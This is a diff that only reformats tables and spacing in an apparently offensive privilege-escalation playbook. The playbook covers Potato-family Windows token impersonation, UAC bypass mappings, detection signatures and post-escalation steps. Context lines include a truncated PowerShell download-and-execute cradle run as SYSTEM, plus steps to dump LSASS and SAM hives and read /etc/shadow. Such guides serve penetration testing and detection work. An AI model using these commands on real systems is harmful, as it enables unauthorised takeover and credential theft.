@@ -40,7 +40,7 @@ sudo -l
 ## MITRE ATT&CK Mapping
 
 | Technique ID | Name | Tools |
-| -------------|------|-------|
+| ------------- | ------ | ------- |
 | T1134.001 | Token Impersonation/Theft | GodPotato, PrintSpoofer, SigmaPotato |
 | T1548.002 | Bypass UAC | fodhelper.exe, eventvwr.exe, CMSTPLUA COM |
 | T1574.001 | DLL Search Order Hijacking | Custom DLL placement |
@@ -50,6 +50,7 @@ sudo -l
 ## 1. Windows Token Impersonation — Potato Family
 
 ### GodPotato (Most Versatile)
+
 ```powershell
 # Execute command as SYSTEM (DCOM-based token impersonation)
 GodPotato.exe -cmd "cmd /c whoami"
@@ -65,6 +66,7 @@ GodPotato.exe -cmd "powershell -ep bypass -c IEX(New-Object Net.WebClient).Downl
 ```
 
 **GodPotato Details:**
+
 - Works on Windows 8 through 11, Server 2012 through 2022
 - Exploits DCOM (Distributed COM) OXID resolver
 - Requires: `SeImpersonatePrivilege` or `SeAssignPrimaryTokenPrivilege`
@@ -115,7 +117,7 @@ SigmaPotato.exe "powershell -ep bypass -c Get-Process"
 ### Choosing the Right Potato
 
 | Tool | OS Range | Method | Best For |
-| ------|----------|--------|----------|
+| ------ | ---------- | -------- | ---------- |
 | GodPotato | Win 8-11, 2012-2022 | DCOM OXID | Default choice, widest support |
 | PrintSpoofer | Win 10, 2016-2019 | Print Spooler pipe | When Spooler is running |
 | SigmaPotato | Extended range | DCOM + .NET reflection | GodPotato alternative |
@@ -123,6 +125,7 @@ SigmaPotato.exe "powershell -ep bypass -c Get-Process"
 | RoguePotato | Win 10 1809+, 2019 | OXID + RPC | When OXID resolver patched |
 
 ### Check Prerequisites
+
 ```powershell
 # Verify you have impersonation privileges
 whoami /priv
@@ -453,7 +456,7 @@ python3 beroot.py
 ## Tools & Resources
 
 | Tool | Platform | Purpose | Key Usage |
-| ------|----------|---------|-----------|
+| ------ | ---------- | --------- | ----------- |
 | GodPotato | Windows | DCOM token impersonation | `-cmd "command"` |
 | PrintSpoofer | Windows | Spooler pipe impersonation | `-i -c cmd` |
 | SigmaPotato | Windows | Extended DCOM impersonation | `"command"` |
@@ -469,7 +472,7 @@ python3 beroot.py
 ## Detection Signatures
 
 | Indicator | Source | Description |
-| -----------|--------|-------------|
+| ----------- | -------- | ------------- |
 | DCOM OXID resolver calls | Network/ETW | GodPotato/SigmaPotato DCOM manipulation |
 | 7045 (Service Install) | System | New service created — service abuse, Potato tools |
 | 4688 + elevated token | Security | Process created with elevated token after impersonation |
@@ -482,6 +485,7 @@ python3 beroot.py
 | Kernel exploit indicators | EDR/AV | Known exploit signatures, memory corruption |
 
 ### Key Detection Rules
+
 ```
 # Potato DCOM detection
 - Process spawned by service account executing as SYSTEM
@@ -514,6 +518,7 @@ Privilege Escalation ─┬─► Credential Access
 ```
 
 **Next steps after privilege escalation:**
+
 - **SYSTEM on Windows** → Dump LSASS, SAM/SECURITY hives → Credential Access skill
 - **SYSTEM on Domain-joined host** → Extract cached domain credentials → Credential Access skill
 - **root on Linux** → Read /etc/shadow, SSH keys, extract secrets → Credential Access skill
